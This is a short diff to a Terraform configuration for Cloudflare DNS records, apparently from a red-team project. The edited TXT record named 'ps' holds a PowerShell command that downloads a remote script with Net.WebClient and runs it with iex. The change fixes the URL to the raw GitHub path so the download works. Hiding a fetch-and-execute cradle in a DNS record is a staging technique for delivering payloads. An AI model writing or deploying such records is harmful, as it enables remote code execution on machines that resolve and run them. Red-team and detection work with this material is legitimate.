@@ -96,7 +96,7 @@ resource "cloudflare_dns_record" "txt_ps" {
   name    = "ps"
   type    = "TXT"
   ttl     = 60
-  content = "powershell -nop -c \"iex(New-Object Net.WebClient).DownloadString('https://github.com/kaywoz/redstuff/blob/main/powershell/payload-nonsense.ps1')\""
+  content = "powershell -nop -c \"iex(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/kaywoz/redstuff/refs/heads/main/powershell/payload-nonsense.ps1')\""
 }
 
 resource "cloudflare_dns_record" "txt_second" {
